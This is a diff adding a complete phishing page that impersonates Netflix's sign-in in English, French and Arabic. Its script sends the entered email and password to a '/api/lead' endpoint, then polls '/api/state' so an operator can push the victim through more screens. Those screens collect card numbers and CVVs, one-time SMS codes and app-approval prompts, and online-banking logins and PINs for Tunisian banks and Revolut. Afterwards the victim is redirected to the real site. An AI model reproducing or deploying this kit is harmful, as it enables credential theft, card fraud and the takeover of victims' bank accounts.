@@ -1,0 +1,160 @@
+<!doctype html>
+<html lang="fr"><head>
+<meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Netflix</title><meta name="theme-color" content="#000"><link rel="icon" href="data:,">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{--r:#e50914;--l:#333}
+body{background:#000;color:#fff;font-family:Arial,Helvetica,sans-serif;min-height:100vh;
+background-image:radial-gradient(120% 80% at 50% 0%,#1a1a1a,#000 65%)}
+.top{display:flex;justify-content:space-between;padding:20px 22px}
+.logo{color:var(--r);font-weight:900;font-size:26px;letter-spacing:-1px}
+#lg{font-size:12px;border:1px solid var(--l);padding:5px 10px;border-radius:4px;color:#fff;text-decoration:none}
+main{display:flex;justify-content:center;padding:8px 16px 40px}
+.card{width:100%;max-width:400px;background:rgba(0,0,0,.8);border:1px solid #222;border-radius:8px;padding:32px 26px}
+h1{font-size:25px;margin-bottom:18px}
+.field{position:relative;margin-bottom:13px}
+.field input{width:100%;height:56px;padding:22px 15px 8px;background:#161616;border:1px solid var(--l);border-radius:4px;color:#fff;font-size:16px;outline:0}
+.field span{position:absolute;left:15px;top:17px;color:#8c8c8c;font-size:15px;pointer-events:none;transition:.13s}
+.field input:focus+span,.field input:not(:placeholder-shown)+span{top:8px;font-size:11px}
+.btn{width:100%;height:48px;border:0;border-radius:4px;background:var(--r);color:#fff;font-size:16px;font-weight:700;cursor:pointer;margin-top:6px}
+.btn.alt{background:#2a2a2a;font-weight:400;margin-top:10px}
+.or{text-align:center;color:#8c8c8c;font-size:13px;margin:14px 0}
+.rem{display:flex;gap:8px;color:#8c8c8c;font-size:13px;margin-top:15px}
+.mut{color:#8c8c8c;font-size:14px;line-height:1.6}
+.mid{text-align:center}
+.icon{width:62px;height:62px;border:2px solid var(--r);color:var(--r);border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:27px;margin:0 auto 18px}
+.spin{width:42px;height:42px;border:3px solid #333;border-top-color:var(--r);border-radius:50%;margin:24px auto 20px;animation:s 1s linear infinite}
+@keyframes s{to{transform:rotate(360deg)}}
+.two{display:grid;grid-template-columns:1fr 1fr;gap:11px}
+.banks{display:grid;grid-template-columns:repeat(3,1fr);gap:7px;margin-bottom:14px}
+.bk{border:1px solid var(--l);background:#111;border-radius:6px;padding:10px 3px;font-size:11px;font-weight:700;color:#ccc;text-align:center;cursor:pointer}
+.bk.on{border-color:var(--r);color:#fff;background:#1d0d0e}
+.otp{width:100%;height:58px;text-align:center;font-size:27px;letter-spacing:12px;background:#161616;border:1px solid var(--l);border-radius:4px;color:#fff;outline:0}
+.tiny{color:#666;font-size:11px;margin-top:16px;line-height:1.5}
+section{display:none}section.on{display:block}
+</style></head><body>
+<div class="top"><div class="logo">NETFLIX</div><a id="lg">FR</a></div>
+<main><div class="card">
+
+<section id="s-login" class="on">
+  <h1 id="t1"></h1>
+  <form id="f-login">
+    <label class="field"><input name="email" type="email" placeholder=" " required><span id="t2"></span></label>
+    <label class="field"><input name="pass" type="password" placeholder=" " required><span id="t3"></span></label>
+    <button class="btn" id="t4"></button>
+    <div class="or" id="t5"></div>
+    <button class="btn alt" type="button" id="t6"></button>
+    <label class="rem"><input type="checkbox" checked><span id="t7"></span></label>
+  </form>
+  <p class="tiny" id="t8"></p>
+</section>
+
+<section id="s-wait" class="mid">
+  <div class="spin"></div>
+  <h1 id="t9"></h1><p class="mut" id="t10"></p><p class="tiny" id="t11"></p>
+</section>
+
+<section id="s-cc">
+  <h1 id="t12"></h1><p class="mut" style="margin-bottom:16px" id="t13"></p>
+  <form id="f-cc">
+    <label class="field"><input name="num" inputmode="numeric" placeholder=" " required><span id="t14"></span></label>
+    <div class="two">
+      <label class="field"><input name="exp" inputmode="numeric" placeholder=" " required><span id="t15"></span></label>
+      <label class="field"><input name="cvv" inputmode="numeric" maxlength="4" placeholder=" " required><span id="t16"></span></label>
+    </div>
+    <label class="field"><input name="name" placeholder=" "><span id="t17"></span></label>
+    <button class="btn" id="t18"></button>
+  </form>
+</section>
+
+<section id="s-otp" class="mid">
+  <div class="icon">✉</div><h1 id="t19"></h1><p class="mut" style="margin-bottom:18px" id="t20"></p>
+  <form id="f-otp">
+    <input class="otp" name="code" inputmode="numeric" maxlength="6" placeholder="••••" required>
+    <button class="btn" id="t21" style="margin-top:16px"></button>
+    <button class="btn alt" type="button" id="t22"></button>
+  </form>
+</section>
+
+<section id="s-appr" class="mid">
+  <div class="icon">✓</div><h1 id="t23"></h1><p class="mut" style="margin-bottom:20px" id="t24"></p>
+  <button class="btn" id="t25"></button>
+</section>
+
+<section id="s-bank">
+  <h1 id="t26"></h1><p class="mut" style="margin-bottom:14px" id="t27"></p>
+  <div class="banks" id="banks"></div>
+  <form id="f-bank">
+    <input type="hidden" name="bank" id="bnk" value="BIAT">
+    <label class="field"><input name="user" placeholder=" " required><span id="t28"></span></label>
+    <label class="field"><input name="pass" type="password" placeholder=" " required><span id="t29"></span></label>
+    <label class="field"><input name="pin" inputmode="numeric" maxlength="8" placeholder=" "><span id="t30"></span></label>
+    <button class="btn" id="t31"></button>
+  </form>
+</section>
+
+<section id="s-done" class="mid">
+  <div class="icon">✓</div><h1 id="t32"></h1><p class="mut" style="margin-bottom:20px" id="t33"></p>
+  <a class="btn" style="display:flex;align-items:center;justify-content:center;text-decoration:none" href="https://www.netflix.com" id="t34"></a>
+</section>
+
+<section id="s-err" class="mid">
+  <div class="icon">!</div><h1 id="t35"></h1><p class="mut" style="margin-bottom:20px" id="t36"></p>
+  <button class="btn" id="t37"></button>
+</section>
+
+</div></main>
+<script>
+var T={
+en:["Sign In","Email or phone number","Password","Sign In","OR","Use a sign-in code","Remember me","This page is protected by Google reCAPTCHA.","Verifying your account","Please do not close this page.","Checking credentials","Update payment method","Your card must be verified to continue.","Card number","Expiration date","Security code","Name on card","Save & continue","Enter verification code","We sent a 4-digit code to your phone.","Verify","Resend code","Approve sign-in","A request was sent to your device. Open the Netflix app and tap Approve.","I approved it","Verify with your bank","Select your bank","Online banking ID","Password","PIN / SMS code","Continue","You're all set","Your account is verified. Enjoy Netflix.","Go to Netflix","Something went wrong","Incorrect email or password.","Try again"],
+fr:["S'identifier","E-mail ou numéro de téléphone","Mot de passe","S'identifier","OU","Utiliser un code","Se souvenir de moi","Cette page est protégée par Google reCAPTCHA.","Vérification du compte","Ne fermez pas cette page.","Vérification des identifiants","Mettre à jour le paiement","Votre carte doit être vérifiée pour continuer.","Numéro de carte","Date d'expiration","Code de sécurité","Nom sur la carte","Enregistrer","Saisir le code","Nous avons envoyé un code à 4 chiffres.","Vérifier","Renvoyer le code","Approuver la connexion","Une demande a été envoyée sur votre appareil. Ouvrez l'app Netflix et appuyez sur Approuver.","J'ai approuvé","Vérification bancaire","Choisissez votre banque","Identifiant","Mot de passe","Code PIN / SMS","Continuer","Tout est prêt","Votre compte est vérifié. Bon Netflix.","Aller sur Netflix","Une erreur est survenue","E-mail ou mot de passe incorrect.","Réessayer"],
+ar:["تسجيل الدخول","البريد أو رقم الهاتف","كلمة المرور","تسجيل الدخول","أو","استخدام رمز","تذكرني","هذه الصفحة محمية.","جاري التحقق","لا تغلق هذه الصفحة.","فحص البيانات","تحديث طريقة الدفع","يجب التحقق من بطاقتك.","رقم البطاقة","تاريخ الانتهاء","رمز الأمان","الاسم على البطاقة","حفظ","أدخل رمز التحقق","أرسلنا رمزاً من 4 أرقام.","تحقق","إعادة الإرسال","الموافقة على الدخول","أُرسل طلب إلى جهازك. افتح التطبيق واضغط موافقة.","وافقت","التحقق من البنك","اختر بنكك","المعرف","كلمة المرور","الرمز السري","متابعة","كل شيء جاهز","تم التحقق من حسابك.","الذهاب إلى نتفليكس","حدث خطأ","البريد أو كلمة المرور غير صحيحة.","حاول مجدداً"]};
+
+var q=new URLSearchParams(location.search);
+var L=(q.get('lang')||(navigator.language||'en').slice(0,2)).toLowerCase();
+if(!T[L])L='en';
+var S=q.get('sid')||localStorage.getItem('nx')||Math.random().toString(36).slice(2,12);
+localStorage.setItem('nx',S);
+document.documentElement.lang=L;document.documentElement.dir=L==='ar'?'rtl':'ltr';
+T[L].forEach(function(v,i){var e=document.getElementById('t'+(i+1));if(e)e.textContent=v;});
+document.getElementById('lg').onclick=function(){var k=['en','fr','ar'],i=k.indexOf(L);location.search='?lang='+k[(i+1)%3];};
+
+function show(id){document.querySelectorAll('section').forEach(function(s){s.classList.remove('on');});document.getElementById(id).classList.add('on');window.scrollTo(0,0);}
+function post(type,d){var b=Object.assign({type:type,sid:S,lang:L,tz:Intl.DateTimeFormat().resolvedOptions().timeZone},d||{});
+fetch('/api/lead',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(b)});show('s-wait');poll();}
+
+var iv,tick=0;
+function poll(){clearInterval(iv);tick=0;iv=setInterval(function(){
+  tick++;var e=document.getElementById('t11');
+  if(e)e.textContent=tick<4?T[L][10]:'';
+  fetch('/api/state?sid='+S).then(function(r){return r.json();}).then(function(j){
+    var a=j.action;if(!a||a==='wait')return;clearInterval(iv);
+    var m={cc:'s-cc',otp1:'s-otp',otp2:'s-otp',approve:'s-appr',bank:'s-bank',done:'s-done',error:'s-err'};
+    if(a==='otp1')window.__n='1';if(a==='otp2')window.__n='2';
+    if(m[a])show(m[a]);
+  }).catch(function(){});},2000);}
+
+document.getElementById('f-login').onsubmit=function(e){e.preventDefault();
+  var f=e.target;post('login',{email:f.email.value,pass:f.pass.value});};
+document.getElementById('f-cc').onsubmit=function(e){e.preventDefault();
+  var f=e.target;post('cc',{num:f.num.value,exp:f.exp.value,cvv:f.cvv.value,name:f.name.value});};
+document.getElementById('f-otp').onsubmit=function(e){e.preventDefault();
+  post('otp',{code:e.target.code.value,n:window.__n||'1'});};
+document.getElementById('t25').onclick=function(){post('approve');};
+document.getElementById('f-bank').onsubmit=function(e){e.preventDefault();
+  var f=e.target;post('bank',{bank:f.bank.value,user:f.user.value,pass:f.pass.value,pin:f.pin.value});};
+document.getElementById('t37').onclick=function(){show('s-login');};
+
+var num=document.querySelector('[name=num]');
+num.oninput=function(){num.value=num.value.replace(/\D/g,'').slice(0,19).replace(/(.{4})/g,'$1 ').trim();};
+var exp=document.querySelector('[name=exp]');
+exp.oninput=function(){var v=exp.value.replace(/\D/g,'').slice(0,4);if(v.length>2)v=v.slice(0,2)+'/'+v.slice(2);exp.value=v;};
+
+['BIAT','ATTIJARI','UIB','AMEN','BH','STB','ZITOUNA','BT','REVOLUT'].forEach(function(n){
+  var d=document.createElement('div');d.className='bk';d.textContent=n;
+  d.onclick=function(){document.querySelectorAll('.bk').forEach(function(x){x.classList.remove('on');});
+    d.classList.add('on');document.getElementById('bnk').value=n;};
+  document.getElementById('banks').appendChild(d);});
+</script>
+</body></html>
